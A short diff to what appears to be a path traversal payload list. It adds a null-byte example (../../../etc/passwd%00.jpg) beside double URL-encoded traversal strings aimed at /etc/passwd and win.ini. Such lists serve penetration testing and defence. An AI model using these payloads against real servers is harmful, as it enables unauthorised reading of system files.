@@ -2,6 +2,11 @@ Double URL-encoded
 ..%252f..%252f..%252fetc%252fpasswd
 ..%252f..%252f..%252fetc/passwd
 %252e%252e%252f%252e%252e%252f%252e%252e%252fetc%252fpasswd
+%00 is the URL-encoded representation of the null byte (ASCII 0x00, NUL character).
+
+In this payload:
+
+../../../etc/passwd%00.jpg
 
 ../../../etc/passwd
 ..\..\..\..\windows\win.ini
